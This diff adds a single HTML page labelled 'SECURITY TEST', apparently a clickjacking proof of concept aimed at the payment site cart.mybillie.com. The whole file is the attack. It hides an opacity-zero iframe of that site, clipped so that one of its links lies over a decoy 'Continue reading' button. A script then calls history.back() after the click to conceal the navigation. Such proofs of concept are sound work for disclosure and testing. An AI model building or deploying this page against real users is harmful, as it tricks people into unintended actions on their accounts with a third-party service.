@@ -1,0 +1,12 @@
+<!doctype html><meta charset=utf-8><title>SECURITY TEST</title>
+<style>body{margin:0;height:850px;font:18px sans-serif;overflow:hidden}main{max-width:600px;margin:120px auto}
+#b{position:absolute;left:460px;top:400px;width:280px;height:40px}
+#f{position:absolute;left:0;top:-84px;width:1200px;height:850px;border:0;opacity:0;z-index:9;clip-path:inset(484px 450px 325px 450px)}</style>
+<main><h2>SECURITY TEST page (mugalatoogin)</h2><p>An ordinary-looking page. Nothing from Billie is visible here.</p><button id=b>Continue reading</button></main>
+<iframe id=f sandbox="allow-scripts allow-same-origin allow-popups allow-popups-to-escape-sandbox"></iframe>
+<script>
+// One link of the invisible frame sits exactly over the button. ?control=1 skips the history step.
+var control=new URLSearchParams(location.search).get('control')==='1',f=document.getElementById('f');
+f.onload=function(){f.onload=null;var h=history.length,t=setInterval(function(){if(history.length>h){clearInterval(t);f.style.pointerEvents='none';if(!control)setTimeout(function(){history.back()},500)}},100)};
+f.src='https://cart.mybillie.com/'+'/'+location.host+location.pathname.replace(/[^/]*$/,'')+'p11.html?n='+encodeURIComponent(new URLSearchParams(location.search).get('n')||'');
+</script>
